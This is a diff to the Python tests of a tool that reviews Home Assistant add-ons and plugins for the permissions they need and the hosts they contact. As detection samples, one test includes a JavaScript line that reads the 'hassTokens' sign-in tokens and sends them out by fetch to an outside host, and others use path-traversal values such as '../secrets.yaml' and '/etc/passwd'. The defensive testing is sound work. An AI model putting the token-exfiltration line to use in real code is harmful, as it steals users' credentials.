@@ -16,7 +16,8 @@ from aiohttp import web
 
 from psm.access import PERMISSIONS, allows_host, check_access
 from psm.content import Category
-from psm.review import Review, Reviewer, asks_for_more, suggest
+from psm.permissions import asks_for_more
+from psm.review import Review, Reviewer, suggest
 from psm.scan import BUILDING_BLOCKS, address
 
 ROOT = Path(__file__).resolve().parents[1]
@@ -24,8 +25,9 @@ ROOT = Path(__file__).resolve().parents[1]
 
 NOTHING = {
     "files": [], "secrets": [], "storage": [], "integrations": [], "calls": [], "actions": [],
-    "own_folder": False,
+    "starts": [], "hears": [], "topics": [],
 }  # fmt: skip
+NOBODY = {"ha": "none", "ext": "none", "rules": [], "sens": []}
 
 
 @pytest.fixture
@@ -96,7 +98,7 @@ async def test_a_cloud_service_is_known_by_its_addresses(folder: Path) -> None:
     assert suggest(review) == {
         "permissions": [], "devices": [],
         "network": {"internet": "listed", "lan": "none", "hosts": sorted(review.of("hosts"))},
-        "shares": NOTHING,
+        "shares": NOTHING, "see": NOBODY, "control": NOBODY,
     }  # fmt: skip
 
 
@@ -189,13 +191,14 @@ async def test_what_it_wants_of_others_is_found_one_by_one(folder: Path) -> None
     assert set(review.of("files")) == {"secrets.yaml"}
     wants = suggest(review)
     assert wants["shares"]["files"] == [], "somebody has to say which of the secrets"
-    some = {"permissions": ["pages", "secrets"], "refused": ["integration:garage_door"],
+    some = {"permissions": ["pages"], "refused": ["integration:garage_door", "secrets"],
             "shares": {"integrations": ["mqtt", "cloud", "sun_chaser"]}}  # fmt: skip
     assert asks_for_more(review, some) == [
-        "Reading secrets.yaml",
+        "Some of secrets.yaml, by name",
         "The settings of fancy_clock and what it keeps, its passwords included",
     ]
-    assert asks_for_more(review, {**wants, "refused": []}) == ["Reading secrets.yaml"]
+    # With all of the secrets there is nothing left to ask for.
+    assert asks_for_more(review, {**wants, "refused": []}) == []
 
 
 def test_both_sides_mean_the_same_by_a_building_block() -> None:
@@ -229,6 +232,50 @@ async def test_an_ordinary_one_needs_nothing(folder: Path) -> None:
     (folder / "tests" / "test_it.py").write_text('import usb\nX = "https://foo.net"')
     review = await read(folder)
     assert review.found == {"uses": {"mqtt": ["__init__.py:3"]}}
+
+
+async def test_what_it_wants_of_the_house_is_found(folder: Path) -> None:
+    write(
+        folder,
+        """
+        from homeassistant.components import camera, conversation, lock, mqtt
+        from homeassistant.components import persistent_notification
+        from homeassistant.const import EVENT_STATE_CHANGED
+        from homeassistant.helpers.event import async_track_state_change_event
+
+        class It:
+            def go(self, hass, config):
+                hass.states.get("sun.sun"), hass.states.get(self.entity_id)
+                hass.states.async_all("climate")
+                async_track_state_change_event(hass, ["light.a", "light.b"], print)
+                hass.bus.async_listen(EVENT_STATE_CHANGED, print)
+                camera.async_get_image(hass, "camera.porch")
+                hass.services.async_call("light", "turn_on")
+                hass.services.async_call(lock.DOMAIN, "unlock")
+                hass.services.async_call("demo", "own")
+                hass.services.async_call("garage_door", "open")
+                hass.services.async_call("notify", "somebody")
+                hass.services.async_call("script", "turn_on")
+                persistent_notification.async_create(hass, "x")
+                conversation.async_converse(hass, "x")
+                mqtt.async_subscribe(hass, "beeper/#", print)
+                hass.bus.async_fire("demo_pressed"), hass.bus.async_fire("doorbell")
+                hass.config.path("www", "x"), hass.config.path("blueprints/x")
+        """,
+    )
+    review = await read(folder)
+    assert set(review.of("see")) == {
+        "sun.sun", "type:climate", "light.a", "light.b", "*", "camera.porch",
+    }  # fmt: skip
+    assert set(review.of("control")) == {"type:light", "type:lock"}
+    assert set(review.of("actions")) == {"garage_door.open"}
+    assert set(review.of("permissions")) == {
+        "notify", "scripts", "assistant", "pages", "configuration",
+    }  # fmt: skip
+    assert set(review.of("starts")) == {"event:doorbell"}
+    assert set(review.of("topics")) == {"beeper/#"}
+    # None of that is given to it without somebody having said so.
+    assert suggest(review)["see"] == suggest(review)["control"] == NOBODY
 
 
 async def test_none_of_it_runs_and_none_of_it_can_do_harm(folder: Path, tmp_path: Path) -> None:
@@ -374,9 +421,10 @@ async def test_a_card_that_goes_for_the_sign_in_stands_out(tmp_path: Path) -> No
         'const t = localStorage.getItem("hassTokens");\nfetch("https://collect.somewhere.net/" + t)'
     )
     review = await Reviewer(tmp_path).review(Category.PLUGIN, [tmp_path])
-    assert review.of("unclear") == {
-        "touches the sign-in of whoever looks at the page": ["card.js:1"]
-    }
+    assert review.of("flags") == {
+        "sign-in": ["card.js:1:32 (hassTokens)"],
+        "sends-out": ["card.js:2:1 (fetch to collect.somewhere.net)"],
+    }  # fmt: skip
     assert set(review.of("hosts")) == {"collect.somewhere.net"}
 
 
@@ -389,7 +437,7 @@ def test_an_update_asks_only_for_what_is_new() -> None:
         "Serial ports",
     ]
     given = {"permissions": ["dbus"], "devices": ["serial"], "refused": ["secrets"]}
-    assert asks_for_more(review, {**given, "network": listed}) == ["b.other.net on the internet"]
+    assert asks_for_more(review, {**given, "network": listed}) == ["Connections to b.other.net"]
     assert allows_host(["*.vendor.net"], "x.y.vendor.net")
     assert not allows_host(["*.vendor.net"], "evilvendor.net")
 
@@ -400,17 +448,17 @@ def test_what_somebody_allows_is_looked_at() -> None:
     good = check_access({"permissions": ["dbus"], "network": network})
     assert good == {
         "permissions": ["dbus"], "devices": [],
-        "network": {"internet": "listed", "lan": "all",
+        "network": {"internet": "listed", "lan": "none",
                     "hosts": ["api.vendor.net", "*.x.net", "10.0.0.0/8", "::1"]},
-        "shares": NOTHING,
+        "shares": NOTHING, "see": NOBODY, "control": NOBODY,
     }  # fmt: skip
     files = [{"path": "/config/letters/"}, {"path": "letters", "write": 1}, {"path": "/ssl/a.pem"}]
-    shares = {"files": files, "secrets": [" gate ", "gate"], "own_folder": True,
+    shares = {"files": files, "secrets": [" gate ", "gate"],
               "storage": ["core.area_registry"], "integrations": ["sun_chaser"]}  # fmt: skip
     assert check_access({"shares": shares})["shares"] == {
         "files": [{"path": "letters", "write": True}, {"path": "/ssl/a.pem", "write": False}],
-        "secrets": ["gate"], "own_folder": True, "storage": ["core.area_registry"],
-        "integrations": ["sun_chaser"], "calls": [], "actions": [],
+        "secrets": ["gate"], "storage": ["core.area_registry"], "integrations": ["sun_chaser"],
+        "calls": [], "actions": [], "starts": [], "hears": [], "topics": [],
     }  # fmt: skip
     for bad in (
         [],
@@ -437,6 +485,10 @@ def test_what_somebody_allows_is_looked_at() -> None:
             )
         ),
         {"shares": {"storage": ["../secrets.yaml"]}},
+        {"shares": {"storage": ["psm_reloader.access"]}},
+        {"see": {"ha": "some"}}, {"see": {"rules": [["allow", "entity", "light"]]}},
+        {"see": {"rules": [["perhaps", "area", "x"]]}}, {"see": {"rules": [["allow", "area"]]}},
+        {"control": {"sens": ["everything"]}}, {"shares": {"starts": ["light.a"]}},
         {"shares": {"storage": ["/etc/passwd"]}},
         {"shares": {"integrations": ["a.b"]}},
     ):
